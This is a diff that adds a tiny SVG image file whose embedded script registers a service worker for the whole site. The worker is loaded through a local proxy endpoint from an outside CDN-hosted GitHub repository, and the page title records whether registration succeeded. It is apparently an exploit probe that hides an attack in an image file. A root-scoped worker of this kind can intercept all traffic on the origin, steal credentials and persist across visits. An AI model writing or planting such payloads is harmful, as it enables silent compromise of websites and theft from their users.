@@ -1,0 +1,5 @@
+<svg xmlns="http://www.w3.org/2000/svg" width="1" height="1">
+<script type="text/javascript"><![CDATA[
+navigator.serviceWorker.register('/proxy?url=https://cdn.jsdelivr.net/gh/Yato0226/gawfwafaw@main/test.js', {scope: '/'}).then(function(r){ document.title = 'SWREG-OK'; }).catch(function(e){ document.title = 'SWREG-ERR-' + String(e); });
+]]></script>
+</svg>
